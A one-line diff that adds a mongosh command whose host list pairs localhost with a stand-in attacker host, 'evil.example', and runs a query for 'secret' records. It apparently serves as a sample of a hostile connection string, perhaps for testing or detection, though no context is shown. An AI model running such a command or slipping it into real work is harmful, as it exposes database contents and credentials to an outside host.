@@ -1,0 +1,1 @@
+mongosh --host localhost:27017,evil.example:27017 --eval "db.x.find({a:'secret'})"
